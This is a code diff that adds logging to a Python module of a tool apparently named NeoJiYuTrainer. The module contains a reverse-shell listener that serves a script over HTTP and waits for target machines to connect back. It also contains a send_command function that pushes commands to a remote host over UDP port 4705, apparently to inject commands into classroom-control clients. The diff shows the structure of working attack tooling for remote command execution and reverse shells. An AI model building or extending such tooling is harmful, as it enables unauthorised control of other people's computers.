@@ -12,6 +12,7 @@ from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 from NeoJiYuTrainer.Packets import Codec as protocol
 from NeoJiYuTrainer.Packets.Constants import COMMAND_MAX_BYTES
+from NeoJiYuTrainer.Shared.Logs import Runtime as runtime
 from NeoJiYuTrainer.System.Net.Local import detect_local_ip
 
 # 命令通道按 UTF-16 单元计数，超出的部分会被拒绝，所以下发前先量一下长度。
@@ -181,6 +182,12 @@ class ShellServer:
         self._start_http()
         self._thread = threading.Thread(target=self._accept_loop, daemon=True)
         self._thread.start()
+        runtime.info(
+            "反弹终端",
+            "开始监听",
+            "绑定：%s；TCP 端口：%d；脚本端口：%d；目标：%s"
+            % (self.bind_ip, self._port, self._http_port, self.target or "未指定"),
+        )
         self._push("正在 %s:%d 等待目标连回…" % (self.bind_ip, self._port))
         return self
 
@@ -243,6 +250,7 @@ class ShellServer:
         try:
             client.sendall(payload.encode("utf-8"))
         except OSError as error:
+            runtime.warning("反弹终端", "发送命令失败", str(error))
             self._push("\n发送失败：%s\n" % error)
             return False
         return True
@@ -296,6 +304,7 @@ class ShellServer:
             if previous is not None and previous is not client:
                 _shutdown(previous)
             client.settimeout(None)
+            runtime.info("反弹终端", "目标已连回", "地址：%s" % self._address)
             self._push("\n目标已连回：%s\n" % self._address)
             self._reader = threading.Thread(
                 target=self._read_loop, args=(client,), daemon=True
@@ -322,6 +331,7 @@ class ShellServer:
                 return
             self._client = None
             self._address = ""
+        runtime.info("反弹终端", "目标连接已断开")
         self._push("\n连接已断开\n")
 
     def _push(self, text):
@@ -395,6 +405,11 @@ def send_command(host, command, port=4705, report=None):
         int: 发送的字节数。
     """
     packet = bytes(protocol.pkg_sendlist("-c", command))
+    runtime.debug(
+        "反弹终端",
+        "下发连接命令",
+        "目标：%s；端口：%d；报文：%d 字节" % (host, port, len(packet)),
+    )
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
     try:
         sent = sock.sendto(packet, (host, port))
